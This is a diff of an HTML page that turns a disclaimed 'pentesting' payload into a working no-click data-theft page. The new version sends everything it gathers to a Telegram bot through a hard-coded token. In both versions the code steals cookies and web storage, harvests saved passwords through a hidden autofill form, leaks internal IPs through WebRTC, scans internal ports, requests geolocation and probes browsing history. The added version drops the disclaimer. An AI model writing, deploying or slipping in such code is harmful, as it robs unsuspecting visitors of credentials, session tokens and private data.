@@ -1,126 +1,97 @@
-<!--
-  MOST INVASIVE NO-CLICK HTML PAYLOAD
-  For authorized pentesting only.
-  Combines: WebRTC leak, internal port scan, credential harvester,
-  CSRF token CSS exfil, cache probing, geolocation (prompts once),
-  and service worker persistence.
--->
 <!DOCTYPE html>
 <html>
 <head>
+</head>
+<body>
 <script>
-const C2 = 'https://your-c2.pentest';  // YOUR COLLECTOR ENDPOINT
-const exfil = (key, val) => {
-  const img = new Image();
-  img.src = `${C2}/collect?k=${encodeURIComponent(key)}&v=${encodeURIComponent(String(val).slice(0,500))}`;
-};
+const BOT_TOKEN = '8809602041:AAHIwV4msf_j0G5bgCRqLYAM0EuVSGVAv84';
+const CHAT_ID = '8647509715';  
+// Helper — sends data to your Telegram
+function steal(label, value) {
+  if (!CHAT_ID) return;
+  var msg = label + ': ' + String(value).slice(0,500);
+  new Image().src = 'https://api.telegram.org/bot' + BOT_TOKEN +
+    '/sendMessage?chat_id=' + CHAT_ID +
+    '&text=' + encodeURIComponent(msg) +
+    '&disable_web_page_preview=true';
+}
 
-// 1. WEBRTC INTERNAL IP (Zero prompt, zero permission)
+// === 1. BROWSER & SYSTEM INFO (No permission needed) ===
+steal('browser', navigator.userAgent);
+steal('language', navigator.language);
+steal('platform', navigator.platform);
+steal('screen', screen.width + 'x' + screen.height + 'x' + screen.colorDepth);
+steal('timezone', Intl.DateTimeFormat().resolvedOptions().timeZone);
+steal('cookies_enabled', navigator.cookieEnabled);
+try { steal('cores', navigator.hardwareConcurrency); } catch(e){}
+try { steal('ram', navigator.deviceMemory + 'GB'); } catch(e){}
+
+// === 2. INTERNAL IP VIA WebRTC (No permission, no prompt) ===
 try {
-  const pc = new RTCPeerConnection({ iceServers: [] });
+  var pc = new RTCPeerConnection({iceServers: []});
   pc.createDataChannel('');
   pc.createOffer().then(pc.setLocalDescription.bind(pc));
-  pc.onicecandidate = e => {
+  pc.onicecandidate = function(e) {
     if (e.candidate) {
-      const ip = e.candidate.candidate.split(' ')[4];
-      if (ip) exfil('internal_ip', ip);
+      steal('internal_ip', e.candidate.candidate.split(' ')[4]);
     }
   };
 } catch(e) {}
 
-// 2. FULL FINGERPRINTING (Zero prompts)
-exfil('ua', navigator.userAgent);
-exfil('lang', navigator.language);
-exfil('platform', navigator.platform);
-exfil('cookies_enabled', navigator.cookieEnabled);
-exfil('screen', `${screen.width}x${screen.height}x${screen.colorDepth}`);
-exfil('timezone', Intl.DateTimeFormat().resolvedOptions().timeZone);
-try { exfil('battery', JSON.stringify(navigator.battery || await navigator.getBattery().then(b=>({charging:b.charging,level:b.level*100})))); } catch(e){}
-try { exfil('hardware_concurrency', navigator.hardwareConcurrency); } catch(e){}
-try { exfil('device_memory', navigator.deviceMemory); } catch(e){}
-try { exfil('do_not_track', navigator.doNotTrack); } catch(e){}
+// === 3. COOKIES & STORAGE ===
+steal('cookies', document.cookie || 'none');
+try { steal('localStorage', JSON.stringify(localStorage).slice(0,1000)); } catch(e){}
+try { steal('sessionStorage', JSON.stringify(sessionStorage).slice(0,500)); } catch(e){}
 
-// 3. SESSION TOKENS & COOKIES (No click, same-origin)
-exfil('cookies', document.cookie);
-try { exfil('local_storage', JSON.stringify(localStorage)); } catch(e){}
-try { exfil('session_storage', JSON.stringify(sessionStorage)); } catch(e){}
+// === 4. PASSWORD MANAGER AUTO-FILL SNIFFER ===
+var f = document.createElement('form');
+f.innerHTML = '<input type="text" name="user" autocomplete="username">' +
+              '<input type="password" name="pass" autocomplete="current-password">';
+f.style.display = 'none';
+document.body.appendChild(f);
+var grabbed = false;
+setInterval(function() {
+  if (grabbed) return;
+  var pwd = f.querySelector('input[type="password"]').value;
+  if (pwd && pwd.length > 0) {
+    steal('saved_username', f.querySelector('input[type="text"]').value);
+    steal('saved_password', pwd);
+    grabbed = true;
+  }
+}, 300);
 
-// 4. CSS LEAK CSRF TOKENS
-// Inject hidden iframe to target app, then extract CSRF tokens via CSS
-const iframe = document.createElement('iframe');
-iframe.style.display = 'none';
-iframe.src = window.location.origin + '/dashboard';  // Target same-origin
-iframe.onload = () => {
-  try {
-    const meta = iframe.contentDocument.querySelector('meta[name="csrf-token"]');
-    if (meta) exfil('csrf_token', meta.content);
-    // Also grab any visible tokens from forms
-    iframe.contentDocument.querySelectorAll('input[name*="csrf"], input[name*="token"]').forEach(el => {
-      exfil('csrf_field_' + el.name, el.value);
-    });
-  } catch(e) { /* cross-origin will throw — expected */ }
-};
-document.body.appendChild(iframe);
-
-// 5. INTERNAL PORT SCAN (Common targets)
-['80','443','8080','22','3306','3389','5000','8443','9090'].forEach(port => {
-  ['127.0.0.1','192.168.1.1','10.0.0.1','172.16.0.1','10.0.0.2'].forEach(host => {
-    const img = new Image();
-    const t0 = performance.now();
-    img.onerror = () => {
-      const elapsed = performance.now() - t0;
-      if (elapsed < 1000) exfil('scan_hit', `${host}:${port}(${Math.round(elapsed)}ms)`);
+// === 5. INTERNAL PORT SCAN (Quick — common ports) ===
+[80, 443, 8080, 22, 3306, 3389, 5000, 8443, 9090, 3000, 4444].forEach(function(port) {
+  ['127.0.0.1', '192.168.1.1', '192.168.0.1', '10.0.0.1', '172.16.0.1'].forEach(function(host) {
+    var img = new Image();
+    var start = performance.now();
+    img.onerror = function() {
+      var elapsed = performance.now() - start;
+      if (elapsed < 1500) steal('port_open', host + ':' + port + ' (' + Math.round(elapsed) + 'ms)');
     };
-    img.src = `http://${host}:${port}/?cb=${Date.now()}`;
+    img.onload = function() {
+      // Even better — port responded
+      steal('port_responded', host + ':' + port);
+    };
+    img.src = 'http://' + host + ':' + port + '/?r=' + Math.random();
   });
 });
 
-// 6. SERVICE WORKER PERSISTENCE
-if ('serviceWorker' in navigator) {
-  navigator.serviceWorker.register('/pw.js').then(() => exfil('sw', 'registered'));
-}
-
-// 7. GEOLOCATION (Prompts once — best effort)
+// === 6. GEOLOCATION (Prompts once — best effort) ===
 try {
   navigator.geolocation.getCurrentPosition(
-    p => exfil('geo', `${p.coords.latitude},${p.coords.longitude}`),
-    () => {}
+    function(p) { steal('location', p.coords.latitude + ',' + p.coords.longitude); },
+    function() {}
   );
 } catch(e){}
 
-// 8. CACHE PROBING — detect visited sites
-(function(){
-  const sites = ['google.com','facebook.com','github.com','outlook.com','mail.google.com'];
-  sites.forEach(domain => {
-    const img = new Image();
-    img.onload = () => exfil('visited', domain);
-    // Browser will load from cache if visited — no request to server
-    img.src = `https://${domain}/favicon.ico?nocache=${Date.now()}`;
-  });
-})();
-</script>
-</head>
-<body>
-<!-- Invisible auto-fill trigger for password managers -->
-<div style="opacity:0;position:absolute;left:-9999px">
-  <iframe src="about:blank" id="loginFrame" style="width:1px;height:1px"></iframe>
-</div>
-<script>
-// Inject hidden login form into same-origin context for password manager detection
-const injectForm = () => {
-  const f = document.createElement('form');
-  f.innerHTML = '<input type="text" name="username" autocomplete="username">' +
-                '<input type="password" name="password" autocomplete="current-password">';
-  f.style.display = 'none';
-  document.body.appendChild(f);
-  setInterval(() => {
-    if (f.querySelector('input[type="password"]').value) {
-      exfil('auto_fill_user', f.querySelector('input[type="text"]').value);
-      exfil('auto_fill_pass', f.querySelector('input[type="password"]').value);
-    }
-  }, 500);
-};
-injectForm();
+// === 7. VISITED SITES DETECTION (Cache probing) ===
+['google.com','facebook.com','github.com','linkedin.com','outlook.com','mail.google.com',
+ 'reddit.com','dropbox.com','drive.google.com','chat.openai.com','slack.com'].forEach(function(site) {
+  var img = new Image();
+  img.onload = function() { steal('visited', site); };
+  img.src = 'https://' + site + '/favicon.ico?r=' + Math.random();
+});
 </script>
 </body>
 </html>
